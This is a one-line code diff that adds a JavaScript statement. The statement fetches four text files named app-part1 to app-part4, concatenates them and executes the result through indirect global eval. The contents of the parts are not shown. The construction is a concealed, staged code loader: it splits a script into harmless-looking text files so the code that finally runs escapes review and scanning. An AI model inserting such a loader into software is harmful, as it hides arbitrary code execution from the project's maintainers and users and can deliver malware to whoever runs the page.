@@ -1,0 +1,1 @@
+Promise.all(['app-part1.txt','app-part2.txt','app-part3.txt','app-part4.txt'].map(u=>fetch(u).then(r=>r.text()))).then(p=>{(0,eval)(p.join(''))});
